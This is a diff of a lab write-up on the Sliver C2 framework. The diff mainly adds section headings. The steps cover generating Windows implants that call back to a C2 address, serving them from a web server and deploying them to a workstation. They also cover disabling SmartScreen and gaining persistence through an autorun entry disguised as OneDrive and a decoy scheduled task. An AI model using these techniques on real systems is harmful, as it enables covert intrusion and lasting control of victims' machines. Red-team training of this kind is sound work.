@@ -16,6 +16,10 @@ It can take a while
 
 ![{49C9CCB9-1FD7-474E-B840-7856D10C7CD6}](https://github.com/user-attachments/assets/00b7afe8-53de-480e-afca-bfb5d8d350b2)
 
+## Task 1 – Working with Sliver
+
+### 1.1 Starting Sliver
+
 open a new tab, start sliver server with the command ```sliver-server```
 
 ![{40EF1275-03CD-420E-A707-C4AEF41BB226}](https://github.com/user-attachments/assets/06801dc9-239a-4a71-a26d-28c39fb30c93)
@@ -40,7 +44,7 @@ and change this value to the port that you want
 
 Then we need to run sliver-server in daemon mode, which does not give us an interactive console. However, if we connect using a client, we can see that it is running on this new port 12345
 
-New Client
+### 1.2 New Client
 
 We create a new client with ```new-operator -n simlab -l 10.0.5.110``` (don't use this IP, add your own)
 
@@ -58,7 +62,9 @@ Check for active sessions with ```sessions```
 
 ![image](https://github.com/user-attachments/assets/f1f93737-7040-4164-97fc-18c91e161c72)
 
-# Task #2 – Creating and Using Implants
+# Task 2 – Creating and Using Implants
+
+## Creating Session Implant
 
 Create profile for session implant with ```profiles new --mtls 10.0.5.110 --format exe --os windows --arch amd64 windows-session```
 
@@ -74,7 +80,7 @@ Now we will create the beacon profile with ```profiles new beacon --mtls 10.0.5.
 
 ![image](https://github.com/user-attachments/assets/e3de0ae3-809d-4185-b788-0cb8992c24d1)
 
-Generating Implants & Starting a Web Server
+### 2.2 Generating Implants & Starting a Web Server
 
 We use two commands to generate a session and beacon implant:
 
@@ -104,6 +110,8 @@ Test connection to server...
 
 ![image](https://github.com/user-attachments/assets/5b0bbe3c-431c-4655-8738-52b840718913)
 
+### 2.3 Preparing a Directory for Our Files
+
 Preparing a directory for our files: run ```sudo mkdir /var/www/html/files``` to create it
 
 Copy the two executables from ~/Public to /var/www/html/files using the command ```sudo cp ~/Public/*.exe /var/www/html/files```
@@ -122,9 +130,13 @@ No sessions so far
 
 ![image](https://github.com/user-attachments/assets/6d0465b6-c490-40e3-9132-73d486d2be8b)
 
+### 3.1 Activating mtls Listener
+
 On the server, activate MTLS listener with ```mtls```
 
 ![image](https://github.com/user-attachments/assets/d84d0607-2d78-467b-8580-b5852e474c12)
+
+### 3.2 Downloading and Deploying Our Implants
 
 Now, we will be testing this with the windows workstation **wks1.** Use it to connect to your kali VM
 
@@ -192,7 +204,9 @@ To avoid any issues moving forward, let's disable this Windows SmartScreen. This
 
 ![image](https://github.com/user-attachments/assets/2e7c5f42-dd6b-4e70-8e7e-7724871e81f1)
 
-# Task #4 – Persistence & Lateral Movement
+# Task 4 – Persistence & Lateral Movement
+
+### 4.1 Uploading the Beacon Implant
 
 We will upload the beacon implant we created earlier to the wks01 target and disguise it as "onedrive.exe"
 
@@ -203,6 +217,8 @@ We will use this command:
 ![image](https://github.com/user-attachments/assets/312d86fb-49a6-4c6b-82c2-6c2f86ed3d4b)
 
 Q&A: Why did we upload the beacon.exe to the C:\Users\Public directory?
+
+### 4.2 Registry - Autorun
 
 We upload beacon.exe to the C:\Users\Public so that it is in a directory that is available to all users, meaning it stays active no matter who is logged in, increasing the persistency of the threat. Changing users will not disable the beacon.
 
@@ -228,7 +244,9 @@ And we can see that "OneDriveUpdater" has been added to the Windows Registry.
 
 ![image](https://github.com/user-attachments/assets/67f1b1ef-fef4-4bd8-9384-0d3026cf2805)
 
-Scheduled Tasks - We will add another persistence mechanism plus a diversion.
+### 4.3 Scheduled Tasks
+ 
+Using Scheduled tasks, We will add another persistence mechanism plus a diversion.
 
 The diversion will be a fake scheduled network task. We will reopen the sliver shell and run:
 
